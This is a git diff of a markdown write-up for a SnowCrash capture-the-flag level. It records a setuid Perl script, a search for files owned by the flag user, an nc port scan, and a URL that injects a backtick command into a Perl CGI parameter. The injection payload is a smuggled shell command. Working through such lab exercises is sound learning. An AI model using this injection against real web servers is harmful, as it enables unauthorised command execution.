@@ -1,5 +1,23 @@
 # Abstract
 
+
+***
+
+
+```shell
+level04@SnowCrash:~$ ls -l
+total 4
+-rwsr-sr-x 1 flag04 level04 152 Mar  5  2016 level04.pl
+```
+
+```shell
+level04@SnowCrash:~$ find / -user flag04 -print 2>/dev/null
+/var/www/level04
+/var/www/level04/level04.pl
+/rofs/var/www/level04
+/rofs/var/www/level04/level04.pl
+```
+
 https://www.cyberciti.biz/faq/linux-port-scanning/
 
 ```shell
@@ -10,7 +28,6 @@ nc -z -v 192.168.178.56 1-10000 2>&1 | grep "succeeded"
 
 http://192.168.178.56:4747/level04.pl?x="\`/bin/getflag\`"
 
-https://www.cyberciti.biz/faq/linux-port-scanning/
 
 
 ***
@@ -78,6 +95,7 @@ https://perldoc.perl.org/perlsub
 
 https://stackoverflow.com/questions/818255/what-does-21-mean
 
+![image](https://user-images.githubusercontent.com/64751701/206800574-e47b6082-c7d4-4d9c-8a2b-28879c9a6367.png)
 
 
 Further links for ShellShock
